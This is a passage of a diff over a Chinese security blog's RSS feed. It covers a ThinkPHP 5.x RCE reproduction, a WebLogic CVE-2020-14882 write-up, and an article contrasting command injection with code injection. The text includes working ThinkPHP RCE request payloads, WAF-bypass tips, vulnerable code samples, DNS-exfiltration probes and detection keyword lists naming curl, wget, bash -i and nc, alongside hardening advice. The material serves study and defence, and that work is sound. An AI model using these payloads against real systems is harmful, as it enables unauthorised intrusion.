-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;_method=__construct&amp;amp;filter[]=system&amp;amp;method=get&amp;amp;server[REQUEST_METHOD]=whoami&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;p&gt;5.1.x：&lt;/p&gt;
-&lt;figure class="codeblock" data-lang="http"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-http" data-lang="http"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="err"&gt;POST /index.php?s=index/\think\Container/invokefunction&amp;amp;function=call_user_func_array&amp;amp;vars[0]=system&amp;amp;vars[1][]=whoami&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;p&gt;两条都用 &lt;code&gt;whoami&lt;/code&gt; 这种只读命令验证，别写文件、别反弹 shell。返回里出现用户名字符串就是通了。&lt;/p&gt;
-&lt;h2 id="打不通怎么查"&gt;打不通怎么查
-&lt;/h2&gt;&lt;ol&gt;
-&lt;li&gt;&lt;strong&gt;&lt;code&gt;?s=&lt;/code&gt; 参数被重写规则吃掉&lt;/strong&gt;：站点用了伪静态，试 &lt;code&gt;/index.php/&lt;/code&gt; 形式或 &lt;code&gt;?s=/index/...&lt;/code&gt;。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;&lt;code&gt;captcha&lt;/code&gt; 路由不存在&lt;/strong&gt;：5.0.x 某些精简版删了验证码模块，换 &lt;code&gt;index/index&lt;/code&gt; 等已存在的路由前缀。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;回 404 带 ThinkPHP 报错页&lt;/strong&gt;：说明框架在，路由没匹配，把 &lt;code&gt;s&lt;/code&gt; 值换成本站真实控制器名。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;回 500 但没有回显&lt;/strong&gt;：&lt;code&gt;system&lt;/code&gt; 被 &lt;code&gt;disable_functions&lt;/code&gt; 禁了，换 &lt;code&gt;print_r(scandir('/'))&lt;/code&gt; 之类看是否只是禁函数。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;WAF 拦 &lt;code&gt;_method&lt;/code&gt;&lt;/strong&gt;：改成 &lt;code&gt;POST&lt;/code&gt; body 打散、或用 &lt;code&gt;get[]&lt;/code&gt; 形式绕。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;版本已经 &amp;gt; 边界&lt;/strong&gt;：转去看该版本的文件上传、模板注入、反序列化，RCE 这条别硬打。&lt;/li&gt;
-&lt;/ol&gt;
-&lt;h2 id="升级之后还剩什么"&gt;升级之后还剩什么
-&lt;/h2&gt;&lt;p&gt;ThinkPHP 5.x 到 5.1.31 之后，这条链是死的，但历史上 5.x 还有几条别的（多语言 &lt;code&gt;lang&lt;/code&gt; 参数、&lt;code&gt;request&lt;/code&gt; 覆盖等），所以&lt;strong&gt;升级到 5.1.41 / 6.x 并关掉 debug&lt;/strong&gt; 才是彻底方案：&lt;/p&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;code&gt;app_debug&lt;/code&gt; 必须 &lt;code&gt;false&lt;/code&gt;，报错页会把路径和 SQL 全吐出来&lt;/li&gt;
-&lt;li&gt;&lt;code&gt;app_trace&lt;/code&gt; 关掉&lt;/li&gt;
-&lt;li&gt;入口文件不要留 &lt;code&gt;index.php&lt;/code&gt; 之外的调试入口&lt;/li&gt;
-&lt;li&gt;老项目升不动的话，网关层对 &lt;code&gt;?s=&lt;/code&gt; 里带反斜杠、带 &lt;code&gt;\think\&lt;/code&gt; 的请求直接拒&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;延伸阅读：&lt;a class="link" href="https://www.souljian.cn/p/751088193/" &gt;Nacos 未授权&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088181/" &gt;用友 NC 常见入口&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088195/" &gt;Fastjson 反序列化&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088133/" &gt;Confluence-OGNL-RCE复&lt;/a&gt;&lt;/p&gt;</description></item><item><title>WebLogic-CVE-2020-14882未授权RCE复现</title><link>https://www.souljian.cn/p/751088158/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088158/</guid><description>&lt;h2 id="一weblogic-rce-利用链"&gt;一、WebLogic RCE 利用链
+&lt;p&gt;版本边界以官方修复 commit 为准，5.0.23 / 5.1.31 之后就堵住了，别把老 payload 往新版本上套。&lt;/p&gt;</description></item><item><title>WebLogic-CVE-2020-14882未授权RCE复现</title><link>https://www.souljian.cn/p/751088158/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088158/</guid><description>&lt;h2 id="一weblogic-rce-利用链"&gt;一、WebLogic RCE 利用链
 &lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;① 发现 → ② 确认版本 → ③ 开启 T3 → ④ 构造 payload → ⑤ 发送 EXP → ⑥ Shell&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
 &lt;h2 id="二漏洞信息"&gt;二、漏洞信息
 &lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;CVE-2020-14882
@@ -608,163 +329,8 @@
 &lt;li&gt;&lt;strong&gt;把 14882 当成 10271&lt;/strong&gt;：一个打 console，一个打 wls-wsat，payload 完全不通用。&lt;/li&gt;
 &lt;/ol&gt;
 &lt;h2 id="五小结"&gt;五、小结
-&lt;/h2&gt;&lt;p&gt;CVE-2020-14882 是 WebLogic 最危险的漏洞之一（无需登录即可 RCE）。防御核心是&lt;strong&gt;升级补丁 + 关闭 T3&lt;/strong&gt;。&lt;/p&gt;
-&lt;p&gt;延伸阅读：&lt;a class="link" href="https://www.souljian.cn/p/751088181/" &gt;用友 NC 常见入口&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088195/" &gt;Fastjson 反序列化&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088193/" &gt;Nacos 未授权&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088179/" &gt;ThinkPHP 5.x RCE&lt;/a&gt;&lt;/p&gt;</description></item><item><title>代码执行与命令执行（RCE）：区别、入口与检测</title><link>https://www.souljian.cn/p/751088128/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088128/</guid><description>&lt;p&gt;&lt;strong&gt;只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。&lt;/strong&gt;&lt;/p&gt;
-&lt;p&gt;很多人把&amp;quot;命令执行&amp;quot;和&amp;quot;代码执行&amp;quot;当同一个词用，实际是两个不同的入口：&lt;strong&gt;命令执行是用户输入拼进了 shell，代码执行是用户输入拼进了解释器&lt;/strong&gt;。结果都叫 RCE，但检测规则、白盒审计的关注点、防御手段都不一样。&lt;/p&gt;
-&lt;p&gt;命令拼接那条链的细节在《&lt;a class="link" href="https://www.souljian.cn/p/751088110/" &gt;命令注入原理与防御&lt;/a&gt;》里，这篇只讲怎么区分和两类入口怎么找。&lt;/p&gt;
-&lt;h2 id="一先分清两条完全不同的链"&gt;一、先分清：两条完全不同的链
-&lt;/h2&gt;&lt;table&gt;
-&lt;thead&gt;
-&lt;tr&gt;
-&lt;th&gt;维度&lt;/th&gt;
-&lt;th&gt;命令执行（OS Command Injection）&lt;/th&gt;
-&lt;th&gt;代码执行（Code Injection）&lt;/th&gt;
-&lt;/tr&gt;
-&lt;/thead&gt;
-&lt;tbody&gt;
-&lt;tr&gt;
-&lt;td&gt;注入点&lt;/td&gt;
-&lt;td&gt;落到系统 shell&lt;/td&gt;
-&lt;td&gt;落到语言解释器/模板引擎/表达式引擎&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;载体&lt;/td&gt;
-&lt;td&gt;&lt;code&gt;system&lt;/code&gt; &lt;code&gt;exec&lt;/code&gt; &lt;code&gt;popen&lt;/code&gt; &lt;code&gt;Runtime.exec&lt;/code&gt;&lt;/td&gt;
-&lt;td&gt;&lt;code&gt;eval&lt;/code&gt; &lt;code&gt;assert&lt;/code&gt; &lt;code&gt;include&lt;/code&gt; &lt;code&gt;SpEL&lt;/code&gt; &lt;code&gt;OGNL&lt;/code&gt; &lt;code&gt;模板&lt;/code&gt;&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;典型分隔符&lt;/td&gt;
-&lt;td&gt;&lt;code&gt;;&lt;/code&gt; &lt;code&gt;&amp;amp;&amp;amp;&lt;/code&gt; &lt;code&gt;|&lt;/code&gt; &lt;code&gt;$()&lt;/code&gt; 反引号&lt;/td&gt;
-&lt;td&gt;语法闭合：&lt;code&gt;&amp;quot;;}&lt;/code&gt;、&lt;code&gt;${}&lt;/code&gt;、&lt;code&gt;%{}&lt;/code&gt;&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;检测特征&lt;/td&gt;
-&lt;td&gt;命令行里出现 &lt;code&gt;curl/wget/bash -i/nc&lt;/code&gt;&lt;/td&gt;
-&lt;td&gt;异常表达式、类加载、模板语法被求值&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;防御落点&lt;/td&gt;
-&lt;td&gt;不拼字符串、走参数数组&lt;/td&gt;
-&lt;td&gt;禁用动态求值、表达式引擎沙箱、白名单类&lt;/td&gt;
-&lt;/tr&gt;
-&lt;/tbody&gt;
-&lt;/table&gt;
-&lt;p&gt;一个反直觉的点：&lt;strong&gt;代码执行往往被误判成命令执行&lt;/strong&gt;。因为最终 payload 也是发一条 &lt;code&gt;bash -c&lt;/code&gt;，看流量像命令注入，但它的根因在模板或表达式那一层——修复时如果只过滤 &lt;code&gt;;&lt;/code&gt; &lt;code&gt;|&lt;/code&gt;，洞还在。&lt;/p&gt;
-&lt;h2 id="二命令执行入口长什么样"&gt;二、命令执行：入口长什么样
-&lt;/h2&gt;&lt;p&gt;只在用户输入进入 shell 拼接时成立：&lt;/p&gt;
-&lt;figure class="codeblock" data-lang="PHP"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-php" data-lang="php"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;// PHP：输入直接进 shell
-&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="nx"&gt;system&lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="s2"&gt;&amp;#34;ping -c 1 &amp;#34;&lt;/span&gt; &lt;span class="o"&gt;.&lt;/span&gt; &lt;span class="nv"&gt;$_GET&lt;/span&gt;&lt;span class="p"&gt;[&lt;/span&gt;&lt;span class="s1"&gt;&amp;#39;ip&amp;#39;&lt;/span&gt;&lt;span class="p"&gt;]);&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="nx"&gt;shell_exec&lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="s1"&gt;&amp;#39;nslookup &amp;#39;&lt;/span&gt; &lt;span class="o"&gt;.&lt;/span&gt; &lt;span class="nv"&gt;$_GET&lt;/span&gt;&lt;span class="p"&gt;[&lt;/span&gt;&lt;span class="s1"&gt;&amp;#39;host&amp;#39;&lt;/span&gt;&lt;span class="p"&gt;]);&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;// 危险点在于 . 拼接，不在 system 本身
-&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;figure class="codeblock" data-lang="Python"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-python" data-lang="python"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# Python：shell=True 才是危险的&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="n"&gt;subprocess&lt;/span&gt;&lt;span class="o"&gt;.&lt;/span&gt;&lt;span class="n"&gt;run&lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="sa"&gt;f&lt;/span&gt;&lt;span class="s2"&gt;&amp;#34;ping &lt;/span&gt;&lt;span class="si"&gt;{&lt;/span&gt;&lt;span class="n"&gt;ip&lt;/span&gt;&lt;span class="si"&gt;}&lt;/span&gt;&lt;span class="s2"&gt;&amp;#34;&lt;/span&gt;&lt;span class="p"&gt;,&lt;/span&gt; &lt;span class="n"&gt;shell&lt;/span&gt;&lt;span class="o"&gt;=&lt;/span&gt;&lt;span class="kc"&gt;True&lt;/span&gt;&lt;span class="p"&gt;)&lt;/span&gt; &lt;span class="c1"&gt;# 危险&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="n"&gt;subprocess&lt;/span&gt;&lt;span class="o"&gt;.&lt;/span&gt;&lt;span class="n"&gt;run&lt;/span&gt;&lt;span class="p"&gt;([&lt;/span&gt;&lt;span class="s2"&gt;&amp;#34;ping&amp;#34;&lt;/span&gt;&lt;span class="p"&gt;,&lt;/span&gt; &lt;span class="n"&gt;ip&lt;/span&gt;&lt;span class="p"&gt;],&lt;/span&gt; &lt;span class="n"&gt;shell&lt;/span&gt;&lt;span class="o"&gt;=&lt;/span&gt;&lt;span class="kc"&gt;False&lt;/span&gt;&lt;span class="p"&gt;)&lt;/span&gt; &lt;span class="c1"&gt;# 安全：参数数组&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;figure class="codeblock" data-lang="java"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-java" data-lang="java"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;// Java&lt;/span&gt;&lt;span class="w"&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="n"&gt;Runtime&lt;/span&gt;&lt;span class="p"&gt;.&lt;/span&gt;&lt;span class="na"&gt;getRuntime&lt;/span&gt;&lt;span class="p"&gt;().&lt;/span&gt;&lt;span class="na"&gt;exec&lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="s"&gt;&amp;#34;ping &amp;#34;&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="o"&gt;+&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="n"&gt;ip&lt;/span&gt;&lt;span class="p"&gt;);&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="c1"&gt;// 危险&lt;/span&gt;&lt;span class="w"&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="k"&gt;new&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="n"&gt;ProcessBuilder&lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="s"&gt;&amp;#34;ping&amp;#34;&lt;/span&gt;&lt;span class="p"&gt;,&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="n"&gt;ip&lt;/span&gt;&lt;span class="p"&gt;)&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="o"&gt;//&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="n"&gt;安全&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;p&gt;判定要点：参数是否&lt;strong&gt;整体&lt;/strong&gt;作为命令串传入。参数数组形式的调用即使有输入也基本安全。&lt;/p&gt;
-&lt;h2 id="三代码执行入口按类型分四类"&gt;三、代码执行：入口按类型分四类
-&lt;/h2&gt;&lt;table&gt;
-&lt;thead&gt;
-&lt;tr&gt;
-&lt;th&gt;类型&lt;/th&gt;
-&lt;th&gt;载体&lt;/th&gt;
-&lt;th&gt;典型场景&lt;/th&gt;
-&lt;th&gt;识别标志&lt;/th&gt;
-&lt;/tr&gt;
-&lt;/thead&gt;
-&lt;tbody&gt;
-&lt;tr&gt;
-&lt;td&gt;动态求值&lt;/td&gt;
-&lt;td&gt;&lt;code&gt;eval&lt;/code&gt; &lt;code&gt;assert&lt;/code&gt; &lt;code&gt;create_function&lt;/code&gt; &lt;code&gt;&amp;lt;%= %&amp;gt;&lt;/code&gt;&lt;/td&gt;
-&lt;td&gt;计算器、表达式工具、插件&lt;/td&gt;
-&lt;td&gt;输入里出现 &lt;code&gt;;&lt;/code&gt; &lt;code&gt;system(&lt;/code&gt; 被原样执行&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;模板注入（SSTI）&lt;/td&gt;
-&lt;td&gt;Twig、Freemarker、Velocity、Thymeleaf&lt;/td&gt;
-&lt;td&gt;邮件模板、报表、错误页&lt;/td&gt;
-&lt;td&gt;&lt;code&gt;{{7*7}}&lt;/code&gt; 返回 49；&lt;code&gt;${7*7}&lt;/code&gt;&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;表达式注入&lt;/td&gt;
-&lt;td&gt;SpEL（&lt;code&gt;#{...}&lt;/code&gt;）、OGNL（&lt;code&gt;%{...}&lt;/code&gt;）&lt;/td&gt;
-&lt;td&gt;Spring、Confluence&lt;/td&gt;
-&lt;td&gt;&lt;code&gt;%{7*7}&lt;/code&gt; 返回 49&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;反序列化&lt;/td&gt;
-&lt;td&gt;Java &lt;code&gt;readObject&lt;/code&gt;、PHP &lt;code&gt;unserialize&lt;/code&gt;&lt;/td&gt;
-&lt;td&gt;缓存、RPC、Cookie&lt;/td&gt;
-&lt;td&gt;请求体是长 base64/二进制魔数&lt;/td&gt;
-&lt;/tr&gt;
-&lt;/tbody&gt;
-&lt;/table&gt;
-&lt;p&gt;SSTI 和表达式注入是&amp;quot;迂回型 RCE&amp;quot;：它不直接拼 shell，而是借用模板引擎的能力。这也是安全设备最容易漏的一类。&lt;/p&gt;
-&lt;p&gt;快速确认的方法：&lt;strong&gt;给一个算术表达式看它算不算&lt;/strong&gt;。&lt;/p&gt;
-&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;输入 {{7*7}} → 页面返回 49 = Twig/Jinja 类 SSTI
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;输入 ${7*7} → 返回 49 = 部分模板或表达式引擎
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;输入 %{7*7} → 返回 49 = OGNL
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;输入 #{7*7} → 返回 49 = SpEL&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;p&gt;这四种预算式是排查模板类 RCE 最快的手段，比上来就发 &lt;code&gt;bash -c&lt;/code&gt; 干净得多，也不容易触发告警。&lt;/p&gt;
-&lt;h2 id="四回显型-vs-盲打"&gt;四、回显型 vs 盲打
-&lt;/h2&gt;&lt;table&gt;
-&lt;thead&gt;
-&lt;tr&gt;
-&lt;th&gt;类型&lt;/th&gt;
-&lt;th&gt;判定方式&lt;/th&gt;
-&lt;th&gt;适用&lt;/th&gt;
-&lt;/tr&gt;
-&lt;/thead&gt;
-&lt;tbody&gt;
-&lt;tr&gt;
-&lt;td&gt;回显型&lt;/td&gt;
-&lt;td&gt;命令输出直接出现在响应里&lt;/td&gt;
-&lt;td&gt;大部分 &lt;code&gt;system&lt;/code&gt;/&lt;code&gt;exec&lt;/code&gt; 且未重定向输出&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;盲打&lt;/td&gt;
-&lt;td&gt;命令不回显&lt;/td&gt;
-&lt;td&gt;&lt;code&gt;exec&lt;/code&gt; 类、输出被丢弃、日志型执行&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;盲打验证&lt;/td&gt;
-&lt;td&gt;时间延迟（&lt;code&gt;sleep 5&lt;/code&gt;）、DNS 外带（&lt;code&gt;nslookup xxx.dnslog&lt;/code&gt;）&lt;/td&gt;
-&lt;td&gt;无回显时唯一可靠手段&lt;/td&gt;
-&lt;/tr&gt;
-&lt;/tbody&gt;
-&lt;/table&gt;
-&lt;p&gt;盲打时优先用 DNS 外带：HTTP 可能被出网策略切断，DNS 请求通常放行。这条在护网溯源里也是反过来的——&lt;strong&gt;看到内网主机对随机域名发起 DNS 请求&lt;/strong&gt;，就要怀疑有人在打盲命令执行。&lt;/p&gt;
-&lt;h2 id="五白盒怎么找grep-规则"&gt;五、白盒怎么找：grep 规则
-&lt;/h2&gt;&lt;p&gt;审计阶段按危险函数清单扫一遍，效率远高于黑盒试 payload。&lt;/p&gt;
-&lt;figure class="codeblock" data-lang="Shell"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;1&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# PHP 危险函数&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;2&lt;/span&gt;&lt;span class="cl"&gt;grep -rE &lt;span class="s2"&gt;&amp;#34;system\(|exec\(|shell_exec|passthru|popen|proc_open|eval\(|assert\(|include(_once)?\(|require(_once)?\(&amp;#34;&lt;/span&gt; --include&lt;span class="o"&gt;=&lt;/span&gt;&lt;span class="s2"&gt;&amp;#34;*.php&amp;#34;&lt;/span&gt; .
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;3&lt;/span&gt;&lt;span class="cl"&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;4&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# Python&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;5&lt;/span&gt;&lt;span class="cl"&gt;grep -rE &lt;span class="s2"&gt;&amp;#34;os\.system|subprocess\.(run|Popen).*shell=True|eval\(|exec\(|pickle\.loads&amp;#34;&lt;/span&gt; --include&lt;span class="o"&gt;=&lt;/span&gt;&lt;span class="s2"&gt;&amp;#34;*.py&amp;#34;&lt;/span&gt; .
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;6&lt;/span&gt;&lt;span class="cl"&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;7&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# Java&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;8&lt;/span&gt;&lt;span class="cl"&gt;grep -rE &lt;span class="s2"&gt;&amp;#34;Runtime\.getRuntime\(\)\.exec|ProcessBuilder|ScriptEngine|readObject&amp;#34;&lt;/span&gt; --include&lt;span class="o"&gt;=&lt;/span&gt;&lt;span class="s2"&gt;&amp;#34;*.java&amp;#34;&lt;/span&gt; .&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;p&gt;扫出来之后再看一件事：&lt;strong&gt;这个函数的参数里有没有外部可控变量&lt;/strong&gt;。有 &lt;code&gt;system()&lt;/code&gt; 不等于有漏洞，这个判断才是审计的核心。&lt;/p&gt;
-&lt;h2 id="六检测与防御落点"&gt;六、检测与防御落点
-&lt;/h2&gt;&lt;p&gt;检测侧（防守/护网）：&lt;/p&gt;
-&lt;ul&gt;
-&lt;li&gt;WAF：&lt;code&gt;;&lt;/code&gt; &lt;code&gt;|&lt;/code&gt; &lt;code&gt;$(&lt;/code&gt; &lt;code&gt;bash -i&lt;/code&gt; 这类特征只是下限，真正该加规则的是模板语法（&lt;code&gt;{{&lt;/code&gt;、&lt;code&gt;%{&lt;/code&gt;、&lt;code&gt;#{&lt;/code&gt;）与表达式求值返回结果的变化&lt;/li&gt;
-&lt;li&gt;主机侧：Web 中间件出现 &lt;code&gt;sh&lt;/code&gt;/&lt;code&gt;bash&lt;/code&gt; 子进程（&lt;code&gt;w3wp&lt;/code&gt;、&lt;code&gt;java&lt;/code&gt;、&lt;code&gt;php-fpm&lt;/code&gt; 不该有交互 shell 子进程）&lt;/li&gt;
-&lt;li&gt;日志侧：单 IP 短时间内大量 5xx + 出现 &lt;code&gt;7*7&lt;/code&gt; 这类探测串&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;防御侧：&lt;/p&gt;
-&lt;figure class="codeblock" data-lang="Config"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-ini" data-lang="ini"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;; PHP：禁用危险函数（注意 eval 无法用 disable_functions 关，只能在代码里不用）&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="na"&gt;disable_functions&lt;/span&gt; &lt;span class="o"&gt;=&lt;/span&gt; &lt;span class="s"&gt;system,exec,shell_exec,passthru,popen,proc_open&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;ul&gt;
-&lt;li&gt;模板引擎关掉动态求值，或使用沙箱模式（Twig 的 &lt;code&gt;SandboxExtension&lt;/code&gt;）&lt;/li&gt;
-&lt;li&gt;Java 侧：表达式引擎白名单类，禁用 &lt;code&gt;Runtime&lt;/code&gt;/&lt;code&gt;ProcessBuilder&lt;/code&gt; 可达路径&lt;/li&gt;
-&lt;li&gt;反序列化：服务端不开 AutoType（Fastjson 的 &lt;code&gt;safeMode&lt;/code&gt;），绝不反序列化不可信输入&lt;/li&gt;
-&lt;/ul&gt;
-&lt;h2 id="小结"&gt;小结
-&lt;/h2&gt;&lt;p&gt;判 RCE 只需回答两个问题：&lt;strong&gt;输入是进了 shell 还是进了解释器&lt;/strong&gt;——进 shell 的查参数拼接，进解释器的查动态求值与模板语法。一个算术表达式（&lt;code&gt;{{7*7}}&lt;/code&gt;）就能把后者试出来，比发一条反弹 shell 干净也快得多。&lt;/p&gt;
-&lt;p&gt;延伸阅读：&lt;a class="link" href="https://www.souljian.cn/p/751088177/" &gt;文件包含&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088190/" &gt;SQL 注入原理&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088338/" &gt;PHP 文件包含进阶&lt;/a&gt;&lt;/p&gt;</description></item><item><title>命令注入原理与防御</title><link>https://www.souljian.cn/p/751088110/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088110/</guid><description>&lt;p&gt;&lt;strong&gt;只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。&lt;/strong&gt;&lt;/p&gt;
+&lt;/h2&gt;&lt;p&gt;CVE-2020-14882 是 WebLogic 最危险的漏洞之一（无需登录即可 RCE）。防御核心是&lt;strong&gt;升级补丁 + 关闭 T3&lt;/strong&gt;。&lt;/p&gt;</description></item><item><title>代码执行与命令执行（RCE）：区别、入口与检测</title><link>https://www.souljian.cn/p/751088128/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088128/</guid><description>&lt;p&gt;&lt;strong&gt;只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。&lt;/strong&gt;&lt;/p&gt;
